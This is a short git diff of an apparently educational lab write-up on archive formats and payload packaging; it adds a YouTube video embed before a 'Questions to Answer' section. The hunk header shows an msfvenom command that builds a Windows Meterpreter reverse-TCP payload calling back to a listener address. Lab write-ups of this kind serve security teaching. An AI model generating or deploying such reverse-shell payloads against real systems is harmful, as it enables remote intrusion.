@@ -384,6 +384,14 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.34 LPORT=5555 -f e
 <h2> CAB Hash </h2>
 <img width="1245" height="457" alt="image" src="https://github.com/user-attachments/assets/288ad6d2-19bc-4adb-8d58-699393c4fe75" />
 
+<h1> Task 3: Video </h1>
+
+<p align="center">
+  <a href="https://www.youtube.com/watch?v=6vIU7ojCW2c">
+    <img src="https://www.youtube.com/watch?v=6vIU7ojCW2c" alt="Watch the video" width="600">
+  </a>
+</p>
+
 <h1> Task 3: Questions to Answer </h1>
 
 <h3> Which archive format produced the smallest file? </h3>
